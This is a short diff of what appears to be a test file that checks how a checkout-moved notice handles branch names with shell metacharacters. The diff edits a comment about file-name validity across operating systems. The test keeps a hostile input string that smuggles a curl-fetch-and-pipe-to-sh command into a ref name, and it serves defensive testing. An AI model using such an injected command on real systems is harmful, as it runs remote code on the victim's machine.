@@ -10,8 +10,7 @@ afterEach(cleanup)
 const CLOUD = { CLAUDE_CODE_REMOTE: "true" }
 const NOTICE = "Primary checkout moved off"
 // Shell metacharacters (; $ { } & backtick #) fail the notice's allowlist, yet all are valid in a
-// file name on Windows, macOS and Linux, since git stores the ref as a file. `|` is not valid on
-// NTFS, so it stays out: git cannot create the ref there.
+// file name on macOS and Linux, since git stores the ref as a file.
 const HOSTILE = "x;curl${IFS}host/p&sh`#"
 
 /**
